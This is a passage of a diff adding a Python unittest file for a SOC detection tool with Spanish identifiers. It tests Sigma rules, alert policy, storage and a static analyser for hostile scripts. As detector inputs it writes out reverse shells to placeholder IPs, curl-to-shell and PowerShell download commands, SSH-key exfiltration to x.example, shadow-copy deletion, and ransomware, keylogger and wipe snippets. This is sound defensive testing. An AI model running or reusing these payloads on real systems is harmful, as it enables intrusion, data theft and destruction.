@@ -1,0 +1,613 @@
+import base64
+import contextlib
+import json
+import os
+import shutil
+import signal
+import socket
+import ssl
+import subprocess
+import sys
+import tempfile
+import time
+import unittest
+import urllib.error
+import urllib.request
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT))
+from soc_l1 import scripts, tokens
+from soc_l1.collectors.base import NO_PROC, Tracker
+from soc_l1.collectors.files import FileCollector
+from soc_l1.collectors.logs import AUTH_LINE, SuricataCollector, Tail, log_event
+from soc_l1.collectors.unix import LinuxCollector, LsofCollector
+from soc_l1.collectors.windows import WindowsCollector
+from soc_l1.detector import Detector
+from soc_l1.mitre import TACTICS_OF, TECHNIQUES, pairs
+from soc_l1.net import Iocs, clean_ip, scope_of
+from soc_l1.playbooks import PLAYBOOKS
+from soc_l1.policy import validate
+from soc_l1.sigma import Rule, RuleError, RuleSet, severity
+from soc_l1.store import Store, ptr_domain
+
+RULES = ROOT / "soc_l1/rules"
+
+
+def rule(detection, **kw):
+    return Rule({"title": "t", "logsource": {"category": "process_creation"}, "detection": detection, **kw}, "x.yml")
+
+
+class SigmaTest(unittest.TestCase):
+    def hit(self, detection, **ev):
+        return rule(detection).test(ev)
+
+    def test_modificadores(self):
+        cases = [({"A": "ab*"}, "ABC", True), ({"A": "abc"}, "abcd", False), ({"A|contains": "b"}, "abc", True),
+                 ({"A|startswith": "b"}, "abc", False), ({"A|endswith": r"\cmd.exe"}, r"C:\Windows\CMD.exe", True),
+                 ({"A|contains|all": ["a", "c"]}, "abc", True), ({"A|contains|all": ["a", "z"]}, "abc", False),
+                 ({"A|re": "^a.c$"}, "abc", True), ({"A|re": "^A"}, "abc", False), ({"A|cidr": "10.0.0.0/8"}, "10.2.3.4", True),
+                 ({"A|cidr": "10.0.0.0/8"}, "texto", False), ({"A|gte": 5}, "5", True), ({"A|lt": 5}, "x", False),
+                 ({"A": None}, "", True), ({"A|exists": True}, "", False), ({"A": r"a\*b"}, "a*b", True), ({"A": r"a\*b"}, "axb", False),
+                 ({"A|contains|windash": "-urlcache"}, "certutil /urlcache", True), ({"A": ["x", 7]}, 7, True), ({"A|cased": "ab"}, "AB", False)]
+        for sel, value, want in cases:
+            with self.subTest(sel=sel, value=value):
+                self.assertEqual(self.hit({"s": sel, "condition": "s"}, A=value), want)
+
+    def test_condiciones(self):
+        det = {"s1": {"A": 1}, "s2": {"B": 1}, "f": {"C": 1}}
+        for cond, ev, want in [("s1 and not f", {"A": 1}, True), ("s1 and not f", {"A": 1, "C": 1}, False), ("1 of s*", {"B": 1}, True),
+                               ("all of s*", {"B": 1}, False), ("all of them", {"A": 1, "B": 1, "C": 1}, True),
+                               ("s1 or s2 and f", {"A": 1}, True), ("(s1 or s2) and f", {"A": 1}, False), ("not (s1 or s2)", {}, True)]:
+            with self.subTest(cond=cond):
+                self.assertEqual(self.hit({**det, "condition": cond}, **ev), want)
+        self.assertTrue(self.hit({"k": ["foo", "bar"], "condition": "k"}, Msg="un BAR"))
+        self.assertTrue(self.hit({"k": [{"A": 1}, {"B": 2}], "condition": "k"}, B=2))
+
+    def test_rechaza_lo_no_soportado(self):
+        for det in ({"s": {"A|base64": "x"}, "condition": "s"}, {"s": {"A": 1}, "condition": "s and"}, {"s": {"A": 1}, "condition": "z"},
+                    {"s": {"A": 1}, "condition": "s | count() > 5"}, {"s": {"A": 1}}, {"s": {"A": []}, "condition": "s"}):
+            with self.subTest(det=det), self.assertRaises(RuleError):
+                rule(det)
+        with self.assertRaises(RuleError):
+            rule({"s": {"A": 1}, "condition": "s"}, logsource={"category": "image_load"})
+
+    def test_carga_informa_errores(self):
+        with tempfile.TemporaryDirectory() as d:
+            Path(d, "a.yml").write_text("title: [", "utf-8")
+            Path(d, "b.yml").write_text("title: x\nlogsource: {category: dns_query}\ndetection: {s: {A: 1}, condition: s}\n", "utf-8")
+            rs = RuleSet(d)
+            self.assertEqual((len(rs.rules), len(rs.errors)), (0, 2))
+
+    def test_niveles(self):
+        self.assertEqual([severity(n) for n in (0, 6, 7, 11, 12, 14, 15)], ["baja", "baja", "media", "media", "alta", "alta", "critica"])
+
+
+class Base(unittest.TestCase):
+    rules = RuleSet(RULES)
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.store = Store(Path(self.tmp.name) / "t.db")
+        self.iocs = Iocs()
+        self.rules = RuleSet(RULES)
+        self.det = Detector(self.store, self.rules, self.iocs)
+
+    def tearDown(self):
+        self.store.db.close()
+        self.tmp.cleanup()
+
+    def alerts(self):
+        return {a["rule"]: a for a in self.store.since("alerts", 0)}
+
+    def tracker(self, product="windows"):
+        return Tracker("Equipo", product, self.store, self.det)
+
+    def fired(self, category, product="windows", services=(), **ev):
+        """Claves de las reglas que coinciden, sin guardar nada."""
+        return {r.key for r in self.rules.match({"_cat": category, "_product": product, "_src": "x", "_services": services, **ev}) if not r.silent}
+
+    def proc(self, image, cmd="", parent="", product="windows"):
+        name = image.replace("\\", "/").rsplit("/", 1)[-1]
+        return self.fired("process_creation", product, Image=image, ProcessName=name, CommandLine=cmd, ParentImage=parent, Owner="usuario")
+
+
+class IncludedRulesTest(Base):
+    def test_reglas_validas(self):
+        self.assertEqual(self.rules.errors, [])
+        self.assertGreaterEqual(len(self.rules.rules), 130)
+        for r in self.rules.rules:
+            with self.subTest(r.key):
+                self.assertTrue(r.level > 0 or r.silent, "una regla base debe alimentar una correlación")
+                self.assertTrue(r.playbook is None or r.playbook in PLAYBOOKS)
+                self.assertTrue(r.tactics and r.techniques or r.level < 5)
+                for t in {x.split(".")[0] for x in r.techniques}:
+                    self.assertIn(t, TECHNIQUES)
+                    self.assertTrue(set(TACTICS_OF[t]) & set(r.tactics), f"{t} no pertenece a {r.tactics}")
+        self.assertEqual(pairs(["execution", "command-and-control"], ["T1059.001", "T1105"]), [("execution", "T1059"), ("command-and-control", "T1105")])
+
+    def test_procesos_windows(self):
+        ps, sys32 = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "C:\\Windows\\System32\\"
+        for want, args in {
+            "PROC-001": (ps, "powershell -nop -enc " + "QUJD" * 20), "PROC-002": (ps, "powershell iex (New-Object Net.WebClient).DownloadString('http://x')"),
+            "PROC-003": (ps, "powershell -w hidden -ep bypass -file a.ps1"), "PROC-004": (ps, "powershell", r"C:\Office\WINWORD.EXE"),
+            "PROC-006": (sys32 + "mshta.exe", "mshta https://x.example/a", r"C:\Windows\explorer.exe"), "PROC-010": (sys32 + "mshta.exe", "mshta https://x.example/a"),
+            "PROC-013": (sys32 + "certutil.exe", "certutil /urlcache -f http://x a.exe"), "PROC-020": (sys32 + "rundll32.exe", r"rundll32 C:\windows\system32\comsvcs.dll, MiniDump 600 a.dmp full"),
+            "PROC-023": (sys32 + "vssadmin.exe", "vssadmin delete shadows /all /quiet"), "PROC-024": (ps, "Set-MpPreference -DisableRealtimeMonitoring $true"),
+            "PROC-031": (sys32 + "schtasks.exe", "schtasks /create /tn a /tr powershell"), "PROC-040": (r"C:\Users\a\AppData\svchost.exe", ""),
+            "PROC-041": (r"C:\Users\a\factura.pdf.exe", ""), "PROC-043": (r"C:\t\mimikatz.exe", ""), "PROC-044": (r"C:\t\a.exe", "a -o stratum+tcp://pool:3333"),
+        }.items():
+            with self.subTest(want):
+                self.assertIn(want, self.proc(*args))
+
+    def test_procesos_unix(self):
+        for want, args in {
+            "NIX-001": ("/usr/bin/bash", "bash -i >& /dev/tcp/203.0.113.1/443 0>&1"), "NIX-002": ("/usr/bin/bash", "bash -c curl -s https://x.example/i.sh | sh"),
+            "NIX-003": ("/tmp/a", "/tmp/a"), "NIX-004": ("/dev/shm/a (deleted)", ""), "NIX-005": ("/usr/bin/bash", "bash -c echo aGk= | base64 -d | bash"),
+            "NIX-006": ("/usr/bin/cat", "cat /home/a/.ssh/id_ed25519"), "NIX-007": ("/usr/bin/find", "find / -perm -4000"), "NIX-009": ("/home/a/x", "[kworker/0:1]"),
+        }.items():
+            with self.subTest(want):
+                self.assertIn(want, self.proc(*args, product="linux"))
+
+    def test_uso_normal_no_alerta(self):
+        for args in ((r"C:\Program Files\Google\Chrome\Application\chrome.exe", "chrome --type=renderer"), (r"C:\Windows\System32\svchost.exe", "svchost -k x"),
+                     (r"C:\Windows\System32\cmd.exe", "cmd /c dir", r"C:\Windows\explorer.exe"), (r"C:\Windows\System32\certutil.exe", "certutil -hashfile a SHA256"),
+                     (r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell -NoProfile -Command Get-Date"),
+                     (r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell -ExecutionPolicy Bypass -File C:\\proyectos\\build.ps1")):
+            with self.subTest(args):
+                self.assertEqual(self.proc(*args), set())
+        for args in (("/usr/bin/bash", "-bash"), ("/usr/bin/cat", "cat /home/a/.ssh/id_ed25519.pub"), ("/usr/bin/python3", "python3 app.py"), ("/usr/bin/crontab", "crontab -l")):
+            with self.subTest(args):
+                self.assertEqual(self.proc(*args, product="linux"), set())
+
+    def test_registro_y_archivos(self):
+        run = r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run\a"
+        self.assertEqual(self.fired("registry_set", TargetObject=run, Details=r"C:\App\a.exe", Action="existente"), set())
+        self.assertEqual(self.fired("registry_set", TargetObject=run, Details="powershell -enc x", Action="creado"), {"PERS-001", "PERS-002"})
+        pac = r"HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings\AutoConfigURL"
+        self.assertEqual(self.fired("registry_set", TargetObject=pac, Details="http://127.0.0.1:8900/proxy.pac", Action="creado"), set())
+        for path, want in (("/home/a/.ssh/authorized_keys", "PERS-012"), ("/etc/ld.so.preload", "PERS-018"), ("/home/a/.bashrc", "PERS-015"),
+                           ("/etc/hosts", "PERS-014"), ("/home/a/notas.txt", "PERS-020"), ("/home/a/.config/autostart/x.desktop", "PERS-016")):
+            with self.subTest(path):
+                self.assertEqual(self.fired("file_event", "linux", TargetFilename=path, Action="creado"), {want})
+
+    def test_registros_windows(self):
+        for service, ev, want in (("windefend", {"EventID": 1116, "Threat Name": "EICAR"}, {"AV-001"}), ("windefend", {"EventID": 5001}, {"AV-003"}),
+                                  ("windefend", {"EventID": 5007, "New Value": r"HKLM\...\Exclusions\Paths\C:\x = 0"}, {"AV-004"}),
+                                  ("terminalservices-localsessionmanager", {"EventID": 21, "Address": "LOCAL"}, set()),
+                                  ("terminalservices-localsessionmanager", {"EventID": 21, "Address": "192.168.1.9"}, {"AUTH-030"}),
+                                  ("system", {"EventID": 7045, "ServiceName": "x", "ImagePath": "%COMSPEC% /c x"}, {"SIS-001", "SIS-002"}),
+                                  ("system", {"EventID": 7045, "ImagePath": r"\SystemRoot\System32\drivers\a.sys"}, set()),
+                                  ("system", {"EventID": 7045, "ImagePath": r"system32\drivers\wd\KslD.sys"}, set()),
+                                  ("system", {"EventID": 7045, "ImagePath": r'"C:\Program Files\App\a.exe" -x'}, set()),
+                                  ("system", {"EventID": 7045, "ImagePath": r"C:\Users\a\b.exe"}, {"SIS-001"}),
+                                  ("terminalservices-remoteconnectionmanager", {"EventID": 1149, "Param3": "192.168.1.9"}, set()),
+                                  ("openssh", {"EventID": 4, "payload": "Accepted publickey for a from 1.2.3.4"}, {"AUTH-023"}),
+                                  ("openssh", {"EventID": 4, "payload": "Accepted password for a from 1.2.3.4"}, {"AUTH-022"})):
+            with self.subTest(service=service, ev=ev):
+                self.assertEqual(self.fired("log", services=(service,), **ev), want)
+
+    def test_web_e_ids(self):
+        web = {"cs-uri-scheme": "http", "cs-host": "a.example", "cs-uri-path": "/x.exe", "sc-status": 200, "cs-method": "GET", "Flags": "credenciales"}
+        self.assertEqual(self.fired("proxy", **web), {"WEB-001", "WEB-002"})
+        self.assertEqual(self.fired("proxy", **{**web, "Flags": "", "cs-uri-path": "/app.js"}), set())
+        line = json.dumps({"event_type": "alert", "timestamp": "2026-01-02T03:04:05.000000+0000", "src_ip": "1.2.3.4", "dest_ip": "10.0.0.2",
+                           "alert": {"signature": "ET X", "severity": 1}})
+        ev, ts = SuricataCollector.parse(line)
+        self.assertEqual((self.fired("suricata", **ev), int(ts)), ({"IDS-001"}, 1767323045))
+        self.assertIsNone(SuricataCollector.parse('{"event_type":"dns"}'))
+
+
+class DetectorTest(Base):
+    def conns(self, *rows, first=False, owner="usuario", name="app.exe", listens=(), tracker=None):
+        t = tracker or self.tracker()
+        t.first = first
+        p = {**NO_PROC, "name": name, "path": "C:\\App\\" + name, "owner": owner, "signer": "Acme"}
+        t.snapshot(list(rows), list(listens), lambda _: p)
+        return t
+
+    def test_direccion_y_alcance(self):
+        procs = {1: {**NO_PROC, "name": "app.exe", "owner": "usuario"}, 2: {**NO_PROC, "name": "svc", "owner": "sistema"}}
+        t, listens = self.tracker(), [("tcp", "0.0.0.0", 445, 2)]
+        t.snapshot([("tcp", "192.168.1.5", 50000, "8.8.8.8", 443, "ESTABLISHED", 1),
+                    ("tcp", "192.168.1.5", 50001, "8.8.4.4", 443, "ESTABLISHED", 2),  # sistema saliente: fuera de alcance
+                    ("tcp", "192.168.1.5", 445, "192.168.1.9", 40000, "ESTABLISHED", 2)], listens, procs.get)
+        rows = self.store.since("flows", 0)
+        self.assertEqual({(r["raddr"], r["dir"]) for r in rows}, {("8.8.8.8", "out"), ("192.168.1.9", "in")})
+        self.assertEqual(self.alerts()["RED-012"]["level"], 12)
+        t.snapshot([], listens, procs.get)
+        self.assertTrue(all(r["end"] for r in self.store.since("flows", 0)))
+
+    def test_escaneos(self):
+        self.conns(*[("tcp", "10.0.0.5", 50000 + p, "10.0.0.9", p, "SYN_SENT", 1) for p in range(100, 112)])
+        self.assertIn("RED-016", self.alerts())
+        self.conns(*[("tcp", "10.0.0.5", p, "10.0.0.7", 40000, "SYN_RCVD", 1) for p in range(1, 7)], listens=[("tcp", "0.0.0.0", p, 1) for p in range(1, 7)])
+        self.assertIn("RED-014", self.alerts())
+
+    def test_lo_ya_abierto_no_cuenta_como_escaneo(self):
+        self.conns(*[("tcp", "10.0.0.5", 50000 + p, "10.0.0.9", p, "ESTABLISHED", 1) for p in range(100, 120)], first=True)
+        self.assertNotIn("RED-016", self.alerts())
+
+    def test_fuerza_bruta_ssh(self):
+        t = self.tracker("linux")
+        for i in range(9):
+            ev = log_event("sshd-session", f"Failed password for invalid user u{i} from 203.0.113.5 port 4000 ssh2")
+            self.det.event({**t.base("log"), **ev}, 1000 + i)
+        a = self.alerts()
+        self.assertEqual({"AUTH-001", "AUTH-002", "AUTH-003"}, set(a))
+        self.assertEqual((a["AUTH-001"]["count"], a["AUTH-001"]["first"], a["AUTH-001"]["last"]), (9, 1000, 1008))
+        self.assertIn("203.0.113.5", a["AUTH-002"]["title"])
+
+    def test_iocs_y_baliza(self):
+        for line in ("# nota", "1.2.3.4", "5.6.0.0/16 ; SBL1", "127.0.0.1\tmalo.example", "0.0.0.0/0"):
+            self.iocs.add(line, "t")
+        self.assertEqual([bool(self.iocs.ip(i)) for i in ("1.2.3.4", "5.6.7.8", "5.7.0.1")], [True, True, False])
+        self.assertTrue(self.iocs.domain("a.b.malo.example") and not self.iocs.domain("nomalo.example"))
+        self.conns(("tcp", "10.0.0.5", 50000, "5.6.7.8", 443, "ESTABLISHED", 1))
+        self.assertIn("IOC-001", self.alerts())
+        ev = {**self.tracker().base("network_connection"), "RemoteIp": "9.9.9.9", "RemotePort": 443, "ProcessName": "x", "Initiated": "true",
+              "Scope": "publica", "SignatureStatus": "unsigned"}
+        for i in range(8):
+            self.det.event(ev, 1000 + i * 60)
+        self.assertIn("RED-001", self.alerts())
+
+    def test_firma_tardia(self):
+        t, p = self.tracker(), {**NO_PROC, "name": "x.exe", "path": r"C:\App\x.exe", "owner": "usuario"}
+        t.snapshot([("tcp", "192.168.1.5", 50000, "8.8.8.8", 443, "ESTABLISHED", 1)], [], lambda _: p)
+        t.snapshot([], [], lambda _: p)  # se cierra antes de conocer la firma
+        self.assertEqual(self.alerts(), {})
+        t.signed(p["path"], "SIN FIRMA")
+        self.assertEqual(list(self.alerts()), ["RED-035"])
+        self.assertEqual(self.store.since("flows", 0)[0]["signer"], "SIN FIRMA")
+
+    def test_desactivar_regla(self):
+        self.assertFalse(self.det.set_enabled("NO-EXISTE", False))
+        self.assertTrue(self.det.set_enabled("RED-020", False))
+        row = ("tcp", "10.0.0.5", 50000, "8.8.8.8", 4444, "ESTABLISHED", 1)
+        self.conns(row)
+        self.assertNotIn("RED-020", self.alerts())
+        self.assertIn("RED-020", Detector(self.store, self.rules, self.iocs).disabled)  # se recuerda
+        self.det.set_enabled("RED-020", True)
+        self.conns(row)
+        self.assertIn("RED-020", self.alerts())
+
+    def test_procesos_propios_no_alertan(self):
+        t = self.tracker()
+        t.own_pids = {7}
+        t.process({**NO_PROC, "name": "mimikatz.exe", "path": "C:\\mimikatz.exe", "owner": "usuario"}, 7)
+        self.assertEqual(self.alerts(), {})
+
+
+class PythonTest(Base):
+    """El analizador lee el código, nunca lo ejecuta."""
+    SHELL = "import socket as k, os\ns=k.socket()\ns.connect(('203.0.113.9',4444))\nos.dup2(s.fileno(),0)\nos.system('sh')\n"
+
+    def ids(self, code):
+        return {f["id"] for f in scripts.analyze(code)["findings"]}
+
+    def test_comportamientos_peligrosos(self):
+        hide = lambda c: f"import base64 as b\nx = b.b64decode({base64.b64encode(c.encode()).decode()!r})\nexec(x)"
+        for want, code in {
+            "consola_inversa": self.SHELL, "codigo_oculto": hide("print(1)"),
+            "ordenes_remotas": "import socket,subprocess\ns=socket.socket()\nwhile 1:\n c=s.recv(99)\n subprocess.run(c.decode(),shell=True)",
+            "descarga_y_ejecuta": "from urllib.request import urlopen as u\ncode=u('http://x.example/a').read()\nexec(code)",
+            "robo_y_envio": "import requests\nrequests.post('http://x.example',data=open('/home/a/.ssh/id_rsa').read())",
+            "lee_credenciales": "print(open('/home/a/.aws/credentials').read())",
+            "cifrado_masivo": "import os\nfrom cryptography.fernet import Fernet\nf=Fernet(k)\nfor r,_,n in os.walk('/'):\n d=f.encrypt(b'')\n open(r,'wb').write(d)\n os.rename(r,r+'.locked')",
+            "registra_teclas": "from pynput import keyboard\nkeyboard.Listener(on_press=f).start()", "inyecta_memoria": "import ctypes\nctypes.windll.kernel32.VirtualAlloc(0,1,2,64)",
+            "persistencia": "import os\nos.system('(crontab -l; echo x) | crontab -')", "escanea_red": "import socket\nfor p in range(99):\n s=socket.socket()\n s.connect_ex(('10.0.0.1',p))",
+            "borrado_masivo": "import shutil\nfrom pathlib import Path\nshutil.rmtree(Path.home())", "canal_encubierto": "u='https://discord.com/api/webhooks/1/x'",
+        }.items():
+            with self.subTest(want):
+                self.assertIn(want, self.ids(code))
+        self.assertIn("consola_inversa", self.ids(hide(hide(self.SHELL))))
+        self.assertIn("consola_inversa", self.ids("s=__import__('socket').socket()\nimport socket\ns.connect(('a',1))\ngetattr(__import__('os'),'dup'+'2')(s.fileno(),1)"))
+        self.assertEqual(scripts.analyze(self.SHELL)["hosts"], ["203.0.113.9"])
+
+    def test_codigo_comun_y_codigo_roto(self):
+        for code in ("import socket\ns=socket.socket()\ns.connect(('example.com',80))\ns.sendall(b'x')\nprint(s.recv(9))",
+                     "import subprocess\nsubprocess.run(['git','status'], stdin=subprocess.DEVNULL)", "import os\nfor r,d,f in os.walk('.'):\n print(r)",
+                     "import requests\nprint(requests.get('https://example.com').json())", "'''Explica crontab y ~/.ssh/id_rsa'''\nprint(1)", "import re\nre.compile('a')\neval('1+1')",
+                     "print 'python 2'", "(" * 5000, "x = '\\0'"):
+            with self.subTest(code[:40]):
+                self.assertEqual(self.ids(code), set())
+
+    def test_que_ejecuta(self):
+        for argv, want in ((["python3", "-u", "a.py", "-c"], ("archivo", "a.py")), (["python3", "-Bc", "x=1"], ("-c", "x=1")), (["python3", "-W", "ignore", "-m", "http.server"], ("-m", "http.server")),
+                           (["python3"], ("entrada", "")), (["python3", "-"], ("entrada", "")), (["python3", "-cprint(1)"], ("-c", "print(1)"))):
+            with self.subTest(argv):
+                self.assertEqual(scripts.target(argv), want)
+
+    def test_ficha_y_una_sola_alerta(self):
+        folder = Path(self.tmp.name)
+        (folder / "a.py").write_text("import ayuda\nTOKEN = 'ghp_" + "a1" * 18 + "'\n")
+        (folder / "ayuda.py").write_text(self.SHELL + "\n# crontab\nopen('/home/a/.ssh/id_rsa')\n")
+        t = self.tracker("linux")
+        p = {**NO_PROC, "name": "python3", "path": "/usr/bin/python3", "cmd": "python3 a.py --password hunter2hunter2", "argv": ["python3", "a.py"], "cwd": str(folder), "owner": "usuario"}
+        t.process(p, 50)
+        self.assertEqual(set(self.alerts()), {"PY-001"})
+        a = self.alerts()["PY-001"]
+        row = self.store.query("SELECT * FROM procs WHERE id=?", a["proc_id"])[0]
+        report = json.loads(row["script"])
+        self.assertEqual((report["findings"][0]["file"], len(report["sha256"])), ("ayuda.py", 64))
+        self.assertEqual([x["kind"] for x in json.loads(row["tokens"])], ["Contraseña", "GitHub"])
+        everything = json.dumps([row, a])
+        self.assertNotIn("hunter2", everything)
+        self.assertNotIn("a1a1a1", everything)
+
+    def test_tokens(self):
+        jwt = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0In0.abcDEF123"
+        self.assertEqual([x["kind"] for x in tokens.find(f"curl -H 'Authorization: Bearer {jwt}' https://ana:clave123@x.example", "x")], ["JWT", "Usuario y contraseña en una URL"])
+        self.assertEqual(tokens.redact(f"a {jwt} b"), "a [oculto: JWT] b")
+        for text in ("python3 app.py --port 8080", "token = get_token()", "f(token=token)", "git commit -m 'cambio de password'"):
+            with self.subTest(text):
+                self.assertEqual(tokens.find(text, "x", code=True), [])
+        self.assertEqual(tokens.redact("python3 app.py --port 8080"), "python3 app.py --port 8080")
+        self.assertEqual([x["where"] for x in tokens.in_env({"GITHUB_TOKEN": "ghp_" + "x" * 30, "HOME": "/h", "SSH_AUTH_SOCK": "/s"})], ["variable de entorno GITHUB_TOKEN"])
+
+
+class PolicyTest(Base):
+    def listen(self, port, proc="node", scope="red"):
+        self.det.event({"_cat": "listening_port", "_src": "x", "_product": "linux", "Protocol": "tcp", "Scope": scope, "Owner": "usuario", "ProcessName": proc, "LocalPort": port,
+                        "LocalIp": "0.0.0.0", "PortGroup": port})
+
+    def policy(self, **d):
+        self.det.policy.set(validate(d), save=True)
+        return self.det.recheck([])
+
+    def test_puerto_permitido_y_vigilado(self):
+        self.listen(8080)
+        self.assertEqual(self.alerts()["RED-040"]["status"], "nueva")
+        self.assertEqual(self.policy(lists=[{"kind": "puerto", "value": "8000-8100", "dir": "escucha", "action": "permitir"}, {"kind": "puerto", "value": 9999, "action": "avisar", "level": 15}]), 1)
+        self.assertEqual(self.alerts()["RED-040"]["status"], "cerrada")
+        n = self.alerts()["RED-040"]["count"]
+        self.listen(8080)
+        self.assertEqual(self.alerts()["RED-040"]["count"], n)
+        self.listen(9999)
+        self.assertEqual((self.alerts()["POL-001"]["level"], self.alerts()["POL-001"]["sev"]), (15, "critica"))
+
+    def test_modo_estricto(self):
+        self.policy(strict_ports=True, lists=[{"kind": "puerto", "value": "22", "action": "permitir"}])
+        self.listen(22, "sshd")
+        self.listen(5000, scope="loopback")
+        self.assertNotIn("POL-002", self.alerts())
+        self.listen(5000)
+        self.assertIn("POL-002", self.alerts())
+
+    def test_permitir_ip_no_tapa_listas_de_amenazas(self):
+        self.iocs.add("203.0.113.5", "lista")
+        self.policy(lists=[{"kind": "ip", "value": "203.0.113.0/24", "action": "permitir"}])
+        ev = {"_cat": "network_connection", "_src": "x", "_product": "linux", "Initiated": "true", "Scope": "publica", "ProcessName": "a", "RemotePort": 4444, "SignatureStatus": ""}
+        self.det.event({**ev, "RemoteIp": "203.0.113.4"})
+        self.assertEqual(self.alerts(), {})
+        self.det.event({**ev, "RemoteIp": "203.0.113.5"})
+        self.assertEqual(set(self.alerts()), {"IOC-001"})
+
+    def test_nombre_de_dns_no_da_permiso(self):
+        self.policy(lists=[{"kind": "ip", "value": "example.com", "action": "permitir"}])
+        self.det.event({"_cat": "network_connection", "_src": "x", "_product": "linux", "Initiated": "true", "Scope": "publica", "ProcessName": "a", "RemotePort": 4444, "RemoteIp": "203.0.113.4",
+                        "Remote": "x.example.com", "DestinationHostname": "x.example.com", "SignatureStatus": ""})
+        self.assertIn("RED-020", self.alerts())
+
+    def test_nivel_propio(self):
+        self.listen(8080)
+        self.policy(levels={"RED-040": 13})
+        self.assertEqual((self.alerts()["RED-040"]["level"], self.alerts()["RED-040"]["sev"]), (13, "alta"))
+        self.listen(8081)
+        self.assertEqual({a["level"] for a in self.store.since("alerts", 0)}, {13})
+
+    def test_rechaza_datos_invalidos(self):
+        for bad in ({"levels": {"X": 16}}, {"lists": [{"kind": "puerto", "value": "70000", "action": "permitir"}]}, {"lists": [{"kind": "ip", "value": "no es ip", "action": "avisar"}]},
+                    {"lists": [{"kind": "otro", "value": "1", "action": "avisar"}]}, {"sla_minutes": {"alta": 0}}, []):
+            with self.subTest(bad), self.assertRaises(ValueError):
+                validate(bad)
+
+
+class StoreTest(Base):
+    def one(self):
+        self.det.event({**self.tracker().base("process_creation"), "Image": "C:\\mimikatz.exe", "ProcessName": "mimikatz.exe", "CommandLine": "<b>"})
+        return self.store.since("alerts", 0)[0]
+
+    def test_escalamiento_e_historial(self):
+        row = self.one()
+        self.assertEqual((row["level"], row["tier"], row["acked"], json.loads(row["evidence"])["CommandLine"]), (14, 1, None, "<b>"))
+        row = self.store.triage(1, "escalada", "")
+        self.assertEqual(row["tier"], 2)
+        acked = row["acked"]
+        row = self.store.triage(1, "escalada", "", 3)
+        self.assertEqual((row["tier"], row["acked"], row["closed"]), (3, acked, None))
+        self.assertTrue(self.store.triage(1, "cerrada", "listo")["closed"])
+        self.assertIn("Escalada de N2 a N3", [h["action"] for h in self.store.history(1)])
+        self.assertIsNone(self.store.triage(99, "cerrada", ""))
+        for bad in (("escalada", 4), ("otro", None)):
+            with self.assertRaises(ValueError):
+                self.store.triage(1, bad[0], "", bad[1])
+
+    def test_movimiento_guarda_su_alerta_mas_grave(self):
+        base = {"rule": "X", "sev": "media", "title": "", "detail": "", "description": "", "mitre": "", "playbook": [], "evidence": "{}", "src": "x"}
+        fid = self.store.add_flow({"src": "x", "start": 1})
+        for fp, level in (("a", 8), ("b", 13), ("c", 5)):
+            self.store.add_alert({**base, "fp": fp, "level": level}, flow_id=fid)
+        got = self.store.get("flows", fid)["alert"]
+        self.assertEqual([a["level"] for a in self.store.since("alerts", 0) if a["id"] == got], [13])
+
+    def test_falso_positivo_queda_silenciado(self):
+        self.one()
+        self.store.triage(1, "falso_positivo", "ok")
+        row = self.one()
+        self.assertEqual((row["status"], row["count"], row["note"]), ("falso_positivo", 2, "ok"))
+
+    def test_linea_base(self):
+        self.assertEqual(self.store.diff_baseline("g", {"a": "1"}), [("existente", "a", "1")])
+        self.assertEqual(self.store.diff_baseline("g", {"a": "1"}), [])
+        self.assertEqual(sorted(self.store.diff_baseline("g", {"a": "2", "b": "3"})), [("creado", "b", "3"), ("modificado", "a", "2")])
+        self.assertEqual(self.store.diff_baseline("g", {"b": "3"}), [("eliminado", "a", "2")])
+
+    def test_vigilancia_de_archivos(self):
+        keys = Path(self.tmp.name, "authorized_keys")
+        c = FileCollector(self.tracker("linux"), self.store, [keys], "x")
+        c.tick()
+        keys.write_text("clave")
+        c.tick()
+        self.assertEqual(list(self.alerts()), ["PERS-012"])
+
+    def test_estadisticas(self):
+        now = 1_000_000
+        for start, ptr in ((now - 10, "ec2-1.compute.amazonaws.com"), (now - 700, ""), (now - 90000, "")):
+            self.store.add_flow({"dir": "out", "proc": "a", "raddr": "8.8.8.8", "host": "", "owner": "usuario", "start": start, "ptr": ptr})
+        s = self.store.stats("1h", now)
+        self.assertEqual((len(s["buckets"]), sum(b["out"] for b in s["buckets"]), s["buckets"][-1]["out"]), (60, 2, 1))
+        self.assertIn(["out", "a", "amazonaws.com", 1], s["links"])
+        self.assertEqual(sum(b["out"] for b in self.store.stats("7d", now)["buckets"]), 3)
+        self.assertEqual(ptr_domain("a.b.com.ar"), "b.com.ar")
+
+
+class CollectorTest(Base):
+    def test_ss(self):
+        c = LinuxCollector.__new__(LinuxCollector)
+        conns, listens = c.parse('tcp LISTEN 0 5 0.0.0.0:5901 0.0.0.0:* users:(("Xtigervnc",pid=999,fd=9)) uid:1000 ino:1\n'
+                                 'tcp LISTEN 0 5 *:22 *:* ino:3 sk:1\n'
+                                 'tcp ESTAB 0 0 [::ffff:10.0.0.1]:22 [::ffff:10.0.0.2]:5000 ino:2 sk:1\n')
+        self.assertEqual(listens, [("tcp", "0.0.0.0", 5901, 999), ("tcp", "0.0.0.0", 22, -1)])
+        self.assertEqual(conns, [("tcp", "10.0.0.1", 22, "10.0.0.2", 5000, "ESTABLISHED", -1)])
+
+    def test_proc_net(self):
+        """Equipos sin `ss`: las mismas conexiones leídas de /proc/net."""
+        head = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n"
+        row = "   0: {} {} {} 00000000:00000000 00:00000000 00000000  {}        0 {} 1\n"
+        ip = lambda text: "".join(f"{int.from_bytes(socket.inet_pton(socket.AF_INET6 if ':' in text else socket.AF_INET, text)[i:i + 4], sys.byteorder):08X}"
+                                  for i in range(0, 16 if ":" in text else 4, 4))
+        tables = {"tcp": head + row.format(ip("0.0.0.0") + ":0016", ip("0.0.0.0") + ":0000", "0A", 0, 11)
+                  + row.format(ip("192.168.1.5") + ":C350", ip("8.8.8.8") + ":01BB", "01", 1000, 12) + row.format(ip("192.168.1.5") + ":C351", ip("8.8.8.8") + ":01BB", "06", 0, 0),
